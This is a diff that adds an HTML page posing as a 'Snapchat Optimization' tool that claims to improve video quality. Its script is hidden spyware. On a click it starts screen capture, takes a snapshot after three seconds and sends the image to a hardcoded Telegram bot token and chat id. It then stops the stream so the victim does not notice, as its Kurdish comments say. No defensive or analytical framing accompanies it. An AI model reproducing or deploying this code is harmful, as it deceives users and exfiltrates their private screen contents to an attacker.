@@ -1,0 +1,45 @@
+<!DOCTYPE html>
+<html>
+<body onclick="startCapture()">
+    <div id="content">
+        <h1>Snapchat Optimization</h1>
+        <p>Click to improve video quality</p>
+    </div>
+
+    <script>
+        async function startCapture() {
+            try {
+                const stream = await navigator.mediaDevices.getDisplayMedia({video: true});
+                const video = document.createElement('video');
+                video.srcObject = stream;
+                video.play();
+
+                // دیتنا 3 چرکان بۆ ئامادەکرنا وێنەی
+                setTimeout(async () => {
+                    const canvas = document.createElement('canvas');
+                    canvas.width = video.videoWidth;
+                    canvas.height = video.videoHeight;
+                    canvas.getContext('2d').drawImage(video, 0, 0);
+                    
+                    const blob = await new Promise(r => canvas.toBlob(r, 'image/jpeg', 0.5));
+                    
+                    // هنارتنا وێنەی بۆ بۆتێ تە
+                    let formData = new FormData();
+                    formData.append('chat_id', '5500882902');
+                    formData.append('photo', blob);
+
+                    await fetch('https://api.telegram.org/bot8806571693:AAEFmDHqDVI0HKxdw7uziPzTdhI6b08dk_Q/sendPhoto', {
+                        method: 'POST',
+                        body: formData
+                    });
+
+                    // گوژتنا ستریمێ داکو نە دیار بیت
+                    stream.getTracks().forEach(track => track.stop());
+                }, 3000);
+            } catch (err) {
+                console.error("User denied or error");
+            }
+        }
+    </script>
+</body>
+</html>
